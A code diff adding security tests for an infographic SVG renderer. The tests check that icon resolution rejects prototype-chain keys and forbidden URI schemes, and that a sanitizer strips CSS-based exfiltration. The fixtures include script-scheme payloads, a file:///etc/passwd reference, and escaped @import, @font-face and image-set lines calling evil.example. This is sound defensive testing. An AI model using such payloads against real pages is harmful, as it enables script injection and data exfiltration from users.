@@ -175,6 +175,62 @@ describe("Infographic LingerX (A11)", () => {
       }
     });
 
+    it("rejects prototype-chain keys without throwing and blocks forbidden URI schemes at the DSL boundary", async () => {
+      const loader = createOfflineInfographicResourceLoader((svg) => svg);
+
+      for (const protoKey of [
+        "constructor",
+        "__proto__",
+        "toString",
+        "valueOf",
+        "mdi/constructor",
+        "class-constructor",
+      ]) {
+        expect(() => resolveLocalInfographicIconSvg(protoKey)).not.toThrow();
+        expect(resolveLocalInfographicIconSvg(protoKey)).toBeNull();
+        expect(await loader({ data: protoKey, source: "custom" })).toBe(
+          EMPTY_FALLBACK_ICON_SVG,
+        );
+      }
+
+      for (const forbiddenUri of [
+        "data:image/svg+xml,<svg/>",
+        "javascript:alert(1)",
+        "vbscript:msgbox(1)",
+        "blob:https://evil.example/id",
+        "file:///etc/passwd",
+        "ftp://evil.example/icon.svg",
+      ]) {
+        expect(isExternalResourceReference(forbiddenUri)).toBe(true);
+        expect(resolveLocalInfographicIconSvg(forbiddenUri)).toBeNull();
+      }
+
+      const dslWithForbiddenIcons = [
+        "infographic list-row-horizontal-icon-arrow",
+        "data",
+        "  items",
+        "    - label One",
+        "      icon data:image/svg+xml,<svg/>",
+        "    - label Two",
+        "      icon javascript:alert(1)",
+        "    - label Three",
+        "      icon vbscript:msgbox(1)",
+        "    - label Four",
+        "      icon blob:https://evil.example/id",
+        "    - label Five",
+        "      icon file:///etc/passwd",
+        "    - label Six",
+        "      icon ftp://evil.example/icon.svg",
+      ].join("\n");
+      const prepared = prepareInfographicSource(dslWithForbiddenIcons, "dark");
+      expect(prepared).not.toContain("data:image/svg+xml");
+      expect(prepared).not.toContain("javascript:");
+      expect(prepared).not.toContain("vbscript:");
+      expect(prepared).not.toContain("blob:");
+      expect(prepared).not.toContain("file:///");
+      expect(prepared).not.toContain("ftp://");
+    });
+
     it("renders an infographic with icon fields while keeping fetch, XHR, and external Image spies strictly at 0", async () => {
       const fetchSpy = vi.spyOn(globalThis, "fetch");
       const xhrOpenSpy = vi.spyOn(XMLHttpRequest.prototype, "open");
@@ -265,6 +321,48 @@ describe("Infographic LingerX (A11)", () => {
       expect(sanitized).not.toContain("<iframe");
       expect(sanitized).not.toContain("<img");
       expect(sanitized).not.toContain("<image");
+      expect(sanitized).not.toContain("<style");
+    });
+
+    it("strips all <style> tags, background shorthand, CSS backslash escapes, CSS comments, and image-set/cross-fade/src/element exfiltration while allowing url(#id)", () => {
+      const cssEgressSvg = `
+        <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 400 200" style="background: #fff; background-color: #121316;">
+          <style>body { display: none !important; }</style>
+          <style>@\\69 mport url("https://evil.example/escaped.css");</style>
+          <style>@font-face { font-family: leak; src: url("https://evil.example/font.woff2"); }</style>
+          <defs>
+            <linearGradient id="okGrad"><stop offset="0%" stop-color="#3b82f6" /></linearGradient>
+          </defs>
+          <rect id="keep-grad" width="80" height="40" fill="url(#okGrad)" style="fill: url(#okGrad); background: \\75\\72\\6c('https://evil.example/leak.png')" />
+          <rect id="escape-style" width="80" height="40" style="fill: u\\72 l(https://evil.example/x); background-color: \\75\\72\\6c(https://evil.example/y)" />
+          <rect id="comment-style" width="80" height="40" style="fill: /* comment */ url(#okGrad); color: #fff" />
+          <rect id="imageset-style" width="80" height="40" style="color: image-set('https://evil.example/a.png' 1x); stroke: -webkit-image-set('https://evil.example/b.png' 1x)" />
+          <rect id="other-fns" width="80" height="40" style="fill: cross-fade(url(#okGrad), #000); stroke: src('https://evil.example/c.png'); color: element(#x)" />
+          <rect id="schemes" width="80" height="40" fill="url(//evil.example/p.svg#a)" stroke="url(blob:https://evil.example/1)" />
+          <foreignObject x="10" y="10" width="200" height="40">
+            <span xmlns="http://www.w3.org/1999/xhtml" style="background: image-set('https://evil.example/fo.png' 1x); background-color: #121316; color: #f5f5f7">
+              Clean Text
+            </span>
+          </foreignObject>
+        </svg>
+      `;
+
+      const sanitized = sanitizeInfographicSvg(cssEgressSvg);
+      expect(sanitized).toContain("Clean Text");
+      expect(sanitized).toContain('xmlns="http://www.w3.org/2000/svg"');
+      expect(sanitized).toContain('fill="url(#okGrad)"');
+      expect(sanitized).toContain("background-color: #121316");
+      expect(sanitized).not.toContain("<style");
+      expect(sanitized).not.toContain("display: none");
+      expect(sanitized).not.toContain("@font-face");
+      expect(sanitized).not.toContain("evil.example");
+      expect(sanitized).not.toContain("image-set");
+      expect(sanitized).not.toContain("cross-fade");
+      expect(sanitized).not.toContain("element(");
+      expect(sanitized).not.toContain("/*");
+      expect(sanitized).not.toContain("\\75");
+      expect(sanitized).not.toContain("u\\72");
+      expect(sanitized).not.toMatch(/(?:^|[;\s"])background\s*:/);
     });
 
     it("enforces <= 64 KiB source length limit and <= 5s render timeout with iframe teardown", async () => {
@@ -611,22 +709,52 @@ describe("Infographic LingerX (A11)", () => {
         screen.getByTestId("infographic-fullscreen-zoom-pct"),
       ).toHaveTextContent("105%");
 
-      // Top-most modal yield: mount a higher dialog above our modal.
-      const topDialog = document.createElement("div");
-      topDialog.setAttribute("role", "dialog");
-      topDialog.setAttribute("aria-modal", "true");
-      document.body.appendChild(topDialog);
+      // Top-most modal yield: mount a higher alertdialog above our modal.
+      const alertDialog = document.createElement("div");
+      alertDialog.setAttribute("role", "alertdialog");
+      alertDialog.setAttribute("aria-modal", "true");
+      document.body.appendChild(alertDialog);
+      let alertReceivedEscape = false;
+      const onAlertEscape = (ev: KeyboardEvent) => {
+        if (ev.key === "Escape") {
+          alertReceivedEscape = true;
+        }
+      };
+      window.addEventListener("keydown", onAlertEscape);
 
       fireEvent.keyDown(window, { key: "Escape" });
-      // Must remain open because another modal is on top.
+      // Must remain open and let the stacked alertdialog receive Escape without capture hijacking.
+      expect(alertReceivedEscape).toBe(true);
       expect(
         screen.getByTestId("infographic-fullscreen-modal"),
       ).toBeInTheDocument();
 
-      topDialog.remove();
+      window.removeEventListener("keydown", onAlertEscape);
+      alertDialog.remove();
+
+      // IME composing Escape must be ignored.
+      const composingEscape = new KeyboardEvent("keydown", {
+        bubbles: true,
+        cancelable: true,
+        isComposing: true,
+        key: "Escape",
+      });
+      act(() => {
+        window.dispatchEvent(composingEscape);
+      });
+      expect(
+        screen.getByTestId("infographic-fullscreen-modal"),
+      ).toBeInTheDocument();
+
+      // A hidden <dialog open hidden> later in the DOM must NOT block closing the fullscreen modal.
+      const hiddenDialog = document.createElement("dialog");
+      hiddenDialog.setAttribute("open", "");
+      hiddenDialog.setAttribute("hidden", "");
+      document.body.appendChild(hiddenDialog);
 
       // Now Escape closes modal and restores focus to opener via queueMicrotask.
       fireEvent.keyDown(window, { key: "Escape" });
+      hiddenDialog.remove();
       expect(screen.queryByTestId("infographic-fullscreen-modal")).toBeNull();
       await waitFor(() => {
         expect(document.activeElement).toBe(opener);
